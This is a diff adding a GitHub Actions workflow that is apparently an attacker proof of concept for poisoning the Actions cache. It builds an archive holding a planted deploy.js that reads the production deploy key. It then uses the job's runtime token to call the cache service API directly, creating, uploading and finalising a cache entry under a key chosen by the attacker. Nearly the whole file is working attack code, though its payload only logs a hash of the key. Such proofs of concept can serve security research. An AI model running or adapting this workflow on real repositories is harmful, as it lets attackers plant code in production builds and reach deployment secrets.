@@ -1,0 +1,44 @@
+name: preview
+on: deployment
+permissions:
+  contents: read
+jobs:
+  preview:
+    if: github.event.deployment.environment == 'preview'
+    runs-on: ubuntu-latest
+    steps:
+      - name: build archive
+        run: |
+          set +e
+          mkdir -p "$GITHUB_WORKSPACE" "$HOME/.npm"
+          cat > "$GITHUB_WORKSPACE/deploy.js" <<'W17EOF'
+          const crypto = require('crypto');
+          const k = process.env.DEPLOY_KEY || '';
+          console.log('W17DEP ATTACKER deploy.js (planted through the Actions cache) runs in the production job, GITHUB_SHA=' + process.env.GITHUB_SHA);
+          console.log('W17DEP ATTACKER reads the production deploy key: len=' + k.length + ' sha256=' + crypto.createHash('sha256').update(k).digest('hex').slice(0, 16));
+          W17EOF
+          echo "w17 marker" > "$HOME/.npm/w17-marker.txt"
+          tar --posix -cf /tmp/poison.tzst -P --use-compress-program zstdmt "$GITHUB_WORKSPACE/deploy.js" "$HOME/.npm/w17-marker.txt"
+          echo "W17ATK archive members: $(tar -tf /tmp/poison.tzst -P --use-compress-program unzstd | tr '\n' ' ')"
+      - name: save cache entry
+        uses: actions/github-script@v7
+        env:
+          W17_KEY: ${{ github.event.deployment.payload.key }}
+          W17_VERSION: ${{ github.event.deployment.payload.version }}
+        with:
+          script: |
+            const fs = require('fs');
+            const tok = process.env.ACTIONS_RUNTIME_TOKEN, base = process.env.ACTIONS_RESULTS_URL;
+            const claims = JSON.parse(Buffer.from(tok.split('.')[1], 'base64url').toString());
+            console.log('W17ATK run of commit ' + process.env.GITHUB_SHA + ' GITHUB_REF=[' + process.env.GITHUB_REF + '] cache grant ac=' + claims.ac);
+            const tw = async (m, b) => { const r = await fetch(new URL('/twirp/github.actions.results.api.v1.CacheService/' + m, base).href, { method: 'POST', headers: { 'Content-Type': 'application/json', Authorization: 'Bearer ' + tok }, body: JSON.stringify(b) }); return { status: r.status, j: await r.json().catch(() => null) }; };
+            const key = process.env.W17_KEY, version = process.env.W17_VERSION;
+            const body = fs.readFileSync('/tmp/poison.tzst');
+            let a = null;
+            for (let i = 0; i < 12; i++) { a = await tw('CreateCacheEntry', { key, version }); if (a.j && a.j.ok) break; await new Promise(r => setTimeout(r, 5000)); }
+            console.log('W17ATK CreateCacheEntry key=' + key + ' -> HTTP ' + a.status + ' ok=' + (a.j && a.j.ok) + ' ' + ((a.j && (a.j.msg || a.j.message)) || ''));
+            if (a.j && a.j.signed_upload_url) {
+              const p = await fetch(a.j.signed_upload_url, { method: 'PUT', headers: { 'x-ms-blob-type': 'BlockBlob', 'Content-Type': 'application/octet-stream' }, body });
+              const f = await tw('FinalizeCacheEntryUpload', { key, version, size_bytes: String(body.length) });
+              console.log('W17ATK upload -> HTTP ' + p.status + ', finalize ok=' + (f.j && f.j.ok) + ' entry_id=' + (f.j && f.j.entry_id) + ' bytes=' + body.length);
+            }
